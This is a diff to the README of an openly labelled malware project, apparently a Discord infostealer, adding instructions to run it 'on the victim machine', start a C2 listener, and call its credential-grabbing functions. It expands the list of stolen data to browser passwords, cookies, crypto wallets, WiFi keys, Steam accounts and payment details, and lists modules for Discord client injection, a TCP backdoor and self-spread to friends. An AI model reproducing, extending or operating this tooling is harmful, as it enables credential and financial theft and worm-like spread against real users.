@@ -117,26 +117,29 @@ sane defaults.
 }
 ```
 
-Then run:
+Then run, on the victim machine:
 
 ```bash
-python main.py          # starts the C2 (server.py)
-# or directly from Python:
+python main.py          # full steal, then holds the C2 backdoor open
 ```
+
+On the operator machine, start the C2 listener:
+
+```bash
+python main.py server
+```
+
+Run the test suite with:
+
+```bash
+python main.py test
+```
+
+You can also call the pieces individually from Python:
 
 ```python
 from malware import grab_credentials
 grab_credentials()      # reads config.json; explicit args override it
-```
-
-You can also call the pieces individually:
-
-```python
-from malware import Injector, grab_credentials
-from malware.inject import inject
-
-inject()                # persistent injection into discord_desktop_core
-grab_credentials(inject_into_discord=True)   # + injection into the live process
 ```
 
 ## Persistent injection (optional)
@@ -160,8 +163,12 @@ startup.
 |------|--------|--------|
 | **Username** | Login popup / PasswordStore | Live plaintext |
 | **Password** | Login popup / DPAPI blob | Decrypted in memory |
-| Session token | leveldb (RAW + AES-GCM) | Base64 string |
+| Session token | leveldb (RAW + AES-GCM + App-Bound) | Base64 string |
 | Cookies | Chromium browsers | DPAPI + App-Bound keys |
+| Browser passwords | Chromium + Firefox | DPAPI / NSS PBES2 |
+| Crypto wallets | MetaMask, Phantom, Electrum, Exodus | LevelDB + JSON |
+| WiFi keys | netsh profiles | Plaintext (key=clear) |
+| Steam accounts | loginusers.vdf | AccountName + SteamID |
 | Email/Phone | Discord API v10 | User field |
 | Nitro/Billing | Payment sources API | Brand, last-4, expiry |
 | Guilds count | Guild state API | Server count |
@@ -187,18 +194,23 @@ startup.
 
 ```
 config.json             The only file to edit: webhook, IP/PORT, flags
-main.py                 Menu and C2 startup
+main.py                 Unified entry point: steal / server / test
 server.py               C2: accepts connections (framed protocol)
 malware/
   ├── __init__.py       grab_credentials(): full pipeline
   ├── config.py         Reads config.json with per-key defaults
   ├── dpapi.py          Shared DPAPI decryption helper
   ├── inject.py         Persistent injection into discord_desktop_core
+  ├── asar.py           Minimal asar reader/writer for packed Discord
   ├── payload.js        JS payload with build-time placeholders
   ├── injector.py       Live process injection (3 strategies)
   ├── credentials.py    Live username + password capture
-  ├── tokens.py         leveldb tokens (RAW + AES-GCM)
-  ├── passwords.py      Browser passwords and cookies
+  ├── tokens.py         leveldb tokens (RAW + AES-GCM + App-Bound)
+  ├── passwords.py      Chromium browser passwords and cookies
+  ├── firefox.py        Firefox logins (NSS key4.db + logins.json)
+  ├── crypto_wallets.py MetaMask, Phantom, Electrum, Exodus
+  ├── wifi.py           WiFi profile keys via netsh
+  ├── steam.py          Steam accounts from loginusers.vdf
   ├── api.py            Discord API v10 enrichment
   ├── restart.py        Graceful Discord restart
   └── backdoor.py       TCP backdoor + self-spread to friends
